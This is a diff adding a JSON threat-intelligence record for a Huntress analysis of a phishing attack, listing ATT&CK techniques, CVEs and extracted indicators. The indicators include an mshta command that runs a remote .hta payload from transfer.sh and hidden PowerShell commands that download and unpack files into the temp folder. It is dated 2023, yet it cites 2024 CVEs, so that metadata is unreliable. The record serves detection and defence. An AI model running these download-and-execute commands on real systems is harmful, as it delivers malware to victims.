@@ -1,0 +1,57 @@
+{
+ "id": "2023-08-17-huntress-gone-phishing-an-analysis-of-a-targeted-user-attack-huntress",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "Gone Phishing: An Analysis of a Targeted User Attack | Huntress",
+ "url": "https://www.huntress.com/blog/gone-phishing-an-analysis-of-a-targeted-user-attack",
+ "published": "2023-08-17",
+ "summary": "Get an inside look at how threat actors use phishing and social engineering tactics to target users and infiltrate organizations.",
+ "techniques": [
+  "T1566.001",
+  "T1204.002",
+  "T1059.003",
+  "T1053.005",
+  "T1027.001"
+ ],
+ "cves": [
+  "CVE-2024-1709",
+  "CVE-2024-1708"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\mshta.exe",
+   "section": "A Recent Example"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\System32\\mshta.exe\" https://transfer.sh/get/RzbMK13oyI/p.hta",
+   "program": "mshta.exe",
+   "section": "A Recent Example"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -WindowStyle Hidden -Command \"Invoke-WebRequest -Uri %url2% -OutFile %temp%\\W2.pdf\"",
+   "program": "powershell.exe",
+   "section": "A Recent Example"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -WindowStyle Hidden -Command \"Invoke-WebRequest -Uri %url% -OutFile %temp%\\mail.zip\"",
+   "program": "powershell.exe",
+   "section": "A Recent Example"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -WindowStyle Hidden -Command \"Expand-Archive -Path %temp%\\mail.zip -DestinationPath %temp%\\mail -Force\"",
+   "program": "powershell.exe",
+   "section": "A Recent Example"
+  }
+ ]
+}
